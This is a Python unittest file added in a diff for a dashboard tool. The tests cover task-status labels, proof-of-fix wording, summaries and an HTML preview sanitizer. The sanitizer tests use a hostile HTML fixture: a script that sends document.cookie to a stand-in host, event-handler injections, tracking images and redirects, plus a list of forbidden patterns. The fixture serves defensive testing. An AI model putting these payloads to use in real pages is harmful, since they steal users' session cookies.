@@ -1,0 +1,217 @@
+"""Dashboard presentation and preview safety, without Streamlit: status, wording, summaries, sanitizing."""
+import json
+from pathlib import Path
+import tempfile
+import unittest
+
+from rockflow.dashboard import view as V
+from rockflow.dashboard.preview import CSP, preview_frame, safe_preview
+from rockflow.verification import PROOF_REASON_CODES
+from rockflow.workspace import STATUS_LABELS, task_status
+
+
+def check(code=0, run=4, skipped=0, error=""):
+    return {"name": "regression", "kind": "behavioral", "code": code, "tests_run": run, "tests_skipped": skipped,
+            "error": error, "output": "", "evidence_error": ""}
+
+
+def ready_run(**changes):
+    run = {"id": "20261130-100000-aaaaaaaaaa", "kind": "change", "status": "ready", "base": "a" * 40,
+           "commit": "b" * 40, "branch": "rockflow/20261130-100000-aaaaaaaaaa", "verification": "behavioral",
+           "request": "Fix the crash", "answers": [],
+           "plan": {"summary": "Guard the division.", "steps": ["Guard it."], "paths": ["a.py"], "checks": []},
+           "selected_checks": [{"name": "regression", "purpose": "Run the suite."}],
+           "attempts": [{"number": 1, "summary": "Guard the division", "checks": [check(skipped=1)],
+                         "review": {"verdict": "pass", "summary": "Correct. One caveat: zero is untested.", "findings": []}}],
+           "proof_of_fix": {"status": "demonstrated", "category": "bug_fix", "reason_code": "fail_before_pass_after",
+                            "fail_to_pass": ["t.py::A.test_x"], "pass_on_both": []}}
+    run.update(changes)
+    return run
+
+
+def turn_view(run=None, **turn):
+    record = {"status": "dispatched", "message": "Fix the crash", "answers": [], "run": (run or {}).get("id")}
+    record.update(turn)
+    return {"turn": record, "run": run, "earlier": [], "settings_changed": False, "directory": None,
+            "run_directory": None}
+
+
+DIFF = ("diff --git a/a.py b/a.py\nindex 1..2 100644\n--- a/a.py\n+++ b/a.py\n@@ -1 +1,2 @@\n-x\n+y\n+z\n"
+        "diff --git a/t.py b/t.py\nnew file mode 100644\n--- /dev/null\n+++ b/t.py\n@@ -0,0 +1 @@\n+test\n")
+
+
+class StatusTests(unittest.TestCase):
+    def test_each_record_state_has_one_plain_status(self):
+        blocked_review = ready_run(status="blocked", failure_category="budget")
+        blocked_review["attempts"][0]["review"] = {"verdict": "block", "summary": "No.", "findings": [{"path": "a.py", "issue": "x"}]}
+        cases = [
+            (turn_view(ready_run(status="needs_input", question="Count leftovers?")), "needs_answer"),
+            (turn_view(None, status="route_question", question="Which option?"), "needs_answer"),
+            (turn_view(blocked_review), "review_blocked"),
+            (turn_view(ready_run(status="blocked", failure_category="rate_limit", retry_at="2026-11-30T15:20:00+00:00")), "stopped"),
+            (turn_view(ready_run(status="blocked", failure_category="model", error="Adapter failed")), "stopped"),
+            (turn_view(ready_run(status="interrupted")), "stopped"),
+            (turn_view(ready_run(status="finalizing")), "stopped"),
+            (turn_view(ready_run()), "ready"),
+            (turn_view(ready_run(acceptance={"status": "accepted", "branch": "refs/heads/main", "commit": "b" * 40,
+                                             "time": "2026-11-30T10:00:00+00:00", "previous": "a" * 40})), "accepted"),
+            (turn_view(ready_run(status="analyzed", kind="analysis")), "answered"),
+            (turn_view(ready_run(status="no_change", summary="Already sorted.")), "no_change"),
+            (turn_view(None, status="select_project"), "stopped"),
+            (turn_view(None, status="handoff_stopped", error="The source revision changed."), "stopped"),
+            (turn_view(None, status="routing", error="intake returned invalid responses"), "stopped"),
+        ]
+        for view, key in cases:
+            with self.subTest(key=key, status=(view["run"] or view["turn"]).get("status")):
+                status = task_status(view)
+                self.assertEqual(status["key"], key)
+                self.assertEqual(status["label"], STATUS_LABELS[key])
+        self.assertTrue(task_status(cases[2][0])["continuable"])
+        self.assertIn("15:20", task_status(cases[3][0])["detail"])
+        self.assertEqual(task_status(cases[0][0])["question"], "Count leftovers?")
+
+    def test_eligibility_turns_a_ready_candidate_into_an_explained_block(self):
+        view = turn_view(ready_run())
+        moved = task_status(view, eligibility={"eligible": False, "state": "target_moved", "target": "main",
+                                               "reason": "Destination branch diverged from the reviewed base"})
+        self.assertEqual((moved["key"], moved.get("blocked")), ("ready", True))
+        self.assertIn("main has moved", moved["detail"])
+        accepted = task_status(view, eligibility={"eligible": False, "state": "accepted", "reason": "Already accepted"})
+        self.assertEqual(accepted["key"], "accepted")
+
+    def test_changed_settings_are_explained(self):
+        view = dict(turn_view(ready_run()), settings_changed=True)
+        status = task_status(view)
+        self.assertEqual(status["key"], "stopped")
+        self.assertIn("earlier settings", status["detail"])
+
+    def test_live_stage_follows_the_newest_recorded_event(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            run_dir = Path(tmp)
+            view = dict(turn_view(ready_run(status="running", attempts=[])), run_directory=run_dir)
+            for event, key in ((dict(stage="model_call", role="plan"), "investigating"),
+                               (dict(stage="model_call", role="implement"), "implementing"),
+                               (dict(stage="check_start", name="regression"), "checking"),
+                               (dict(stage="model_call", role="review"), "checking")):
+                with (run_dir / "events.jsonl").open("a") as stream:
+                    stream.write(json.dumps(event) + "\n")
+                with self.subTest(event=event):
+                    status = task_status(view, live=True)
+                    self.assertEqual((status["key"], status["live"]), (key, True))
+            with (run_dir / "events.jsonl").open("a") as stream:
+                stream.write('{"stage": "model_ca')  # A line still being written is ignored.
+            self.assertEqual(task_status(view, live=True)["key"], "checking")
+
+
+class WordingTests(unittest.TestCase):
+    def test_proof_wording_comes_from_status_category_and_code_only(self):
+        demonstrated = V.proof_copy(ready_run())
+        self.assertEqual(demonstrated[:2], ("Fix demonstrated", "green"))
+        feature = V.proof_copy(ready_run(proof_of_fix={"status": "not_applicable", "category": "new_feature",
+                                                       "reason_code": "new_feature", "fail_to_pass": [], "pass_on_both": []}))
+        self.assertEqual(feature[:2], ("No before/after test expected", "gray"))
+        self.assertIn("new behavior", feature[2])
+        refactor = V.proof_copy(ready_run(proof_of_fix={
+            "status": "not_applicable", "category": "refactor", "reason_code": "behavior_preserving_refactor",
+            "fail_to_pass": [], "pass_on_both": [],
+            "regression": [{"check": "regression", "baseline": {"code": 0, "tests_run": 38}, "candidate": {"code": 0, "tests_run": 38}}]}))
+        self.assertIn("38 before, 38 after", refactor[2])
+        sentences = set()
+        for code in PROOF_REASON_CODES:
+            run = ready_run(proof_of_fix={"status": "not_demonstrated", "category": "bug_fix", "reason_code": code,
+                                          "fail_to_pass": [], "pass_on_both": [], "reason": "IGNORED WORDING"})
+            label, tone, sentence = V.proof_copy(run)
+            if code in ("fail_before_pass_after", "new_feature", "behavior_preserving_refactor"):
+                continue
+            self.assertEqual((label, tone), ("Not demonstrated", "orange"))
+            self.assertNotIn("IGNORED", sentence)
+            sentences.add(sentence)
+        self.assertEqual(len(sentences), len(PROOF_REASON_CODES) - 3)  # Each unproven reason reads differently.
+
+    def test_historical_proof_without_a_code_gets_generic_wording(self):
+        old = ready_run(proof_of_fix={"status": "not_demonstrated", "fail_to_pass": [], "pass_on_both": [],
+                                      "reason": "Changed tests raised errors on the baseline instead of failing an assertion"})
+        label, _, sentence = V.proof_copy(old)
+        self.assertEqual(label, "Not demonstrated")
+        self.assertIn("No test was seen failing", sentence)  # Not inferred from the reason text.
+        self.assertIsNone(V.proof_copy(ready_run(proof_of_fix=None)))
+
+    def test_caveats_come_from_structured_fields(self):
+        run = ready_run(proof_of_fix={"status": "not_demonstrated", "category": "bug_fix", "reason_code": "baseline_errors",
+                                      "fail_to_pass": [], "pass_on_both": [], "warnings": ["Requested as behavior-preserving"]},
+                        verification="static_only")
+        found = V.caveats(run)
+        self.assertTrue(any(c.startswith("Proof of fix is not demonstrated") for c in found))
+        self.assertIn("1 test skipped in regression.", found)
+        self.assertIn("Behavior is unverified: no behavioral check ran.", found)
+        self.assertIn("Requested as behavior-preserving", found)
+        self.assertEqual(V.reviewer_note(run), "Correct. One caveat: zero is untested.")
+
+    def test_summary_rows_follow_the_approved_order(self):
+        view = dict(turn_view(ready_run()), status={"key": "ready"})
+        rows = V.summary_rows(view, DIFF, {"eligible": True, "state": "ready"})
+        self.assertEqual([name for _, name, _ in rows], ["Plan", "Changes", "Checks", "Review", "Proof", "Decision"])
+        text = dict((name, value) for _, name, value in rows)
+        self.assertEqual(text["Changes"], "2 files, +3 −1: a.py, t.py")
+        self.assertIn("4 tests passed, 1 skipped", text["Checks"])
+        self.assertIn("1 thing worth knowing", text["Decision"])
+        moved = V.summary_rows(view, DIFF, {"eligible": False, "state": "target_moved",
+                                            "reason": "Destination branch diverged from the reviewed base"})
+        self.assertIn("diverged", moved[-1][2])
+        analysis = ready_run(status="analyzed", kind="analysis", analysis={
+            "summary": "s", "findings": [{"claim": "c", "evidence": ["a.py"], "qualification": "q"}],
+            "recommendation": "r", "alternatives": ["a", "b"], "tradeoffs": [], "open_questions": [], "verification": "v"})
+        rows = V.summary_rows(dict(turn_view(analysis), status={"key": "answered"}), "", None)
+        self.assertEqual([name for _, name, _ in rows[:2]], ["Findings", "Options"])
+        self.assertIn("3 options", rows[1][2])
+
+    def test_model_used_reads_the_record_or_falls_back(self):
+        selected = ready_run(model_selection={"mode": "automatic", "purpose": "changes", "name": "Birch",
+                                              "api_type": "dialogue-v2", "deployment": "birch-std-r4"})
+        self.assertEqual(V.model_used(turn_view(selected)), "Birch (Automatic)")
+        self.assertEqual(V.model_used(turn_view(ready_run(model="project adapter"))), "project adapter")
+        self.assertEqual(V.model_used(turn_view(None)), "Project default")
+
+
+class PreviewSafetyTests(unittest.TestCase):
+    HOSTILE = """<!doctype html><html><head><meta http-equiv="refresh" content="0;url=https://example.invalid/">
+<base href="https://example.invalid/"><link rel="stylesheet" href="https://example.invalid/a.css">
+<link rel="dns-prefetch" href="//example.invalid"><title>T</title>
+<style>@import url("https://example.invalid/b.css"); body{background:url(https://example.invalid/x.png);color:#123}</style>
+<script>fetch('https://example.invalid/steal?'+document.cookie)</script></head>
+<body onload="alert(1)"><h1 style="background:url('https://example.invalid/y.png')">Card</h1>
+<img src="https://example.invalid/track.png" srcset="https://example.invalid/2x.png 2x" alt="pic">
+<img src="data:image/png;base64,iVBORw0KGgo=" alt="ok">
+<a href="https://example.invalid/go" target="_top" ping="https://example.invalid/p">Leave</a><a href="#steps">Steps</a>
+<form action="https://example.invalid/post"><input name="q"><button formaction="https://example.invalid/x">Go</button></form>
+<iframe src="https://example.invalid/frame"></iframe><object data="x.swf"></object><svg><use xlink:href="https://example.invalid/s.svg#a"/></svg>
+<noscript><img src="https://example.invalid/n.png"></noscript><p onclick="steal()">Prep &amp; cook: 15 min</p></body></html>"""
+
+    def test_scripts_handlers_and_every_external_reference_are_removed(self):
+        safe = safe_preview(self.HOSTILE)
+        lowered = safe.lower()
+        for forbidden in ("<script", "onload", "onclick", "example.invalid", "<link", "<base", "refresh",
+                          "<iframe", "<object", "@import", "<noscript", "formaction", "ping=", "srcset", "target="):
+            with self.subTest(forbidden):
+                self.assertNotIn(forbidden, lowered)
+        self.assertIn('src="data:image/png;base64,iVBORw0KGgo="', safe)
+        self.assertIn('href="#steps"', safe)
+        self.assertIn("<h1", safe)
+        self.assertIn("Prep &amp; cook: 15 min", safe)
+        self.assertIn("color:#123", safe)
+
+    def test_policy_is_first_and_the_frame_is_fully_sandboxed(self):
+        safe = safe_preview("<p>Card</p>")
+        self.assertTrue(safe.startswith('<!doctype html><html><head><meta charset="utf-8">'
+                                        f'<meta http-equiv="Content-Security-Policy" content="{CSP}">'))
+        for directive in ("default-src 'none'", "form-action 'none'", "img-src data:"):
+            self.assertIn(directive, CSP)
+        frame = preview_frame("<p>one</p>\n<p>two</p>", title="a.html")
+        self.assertIn('sandbox=""', frame)
+        self.assertNotIn("allow-", frame)
+        self.assertNotIn("\n", frame)  # One line, so markdown keeps the iframe tag whole.
+        self.assertIn("&lt;p&gt;one&lt;/p&gt;&#10;&lt;p&gt;two&lt;/p&gt;", frame)
+
+
+if __name__ == "__main__":
+    unittest.main()
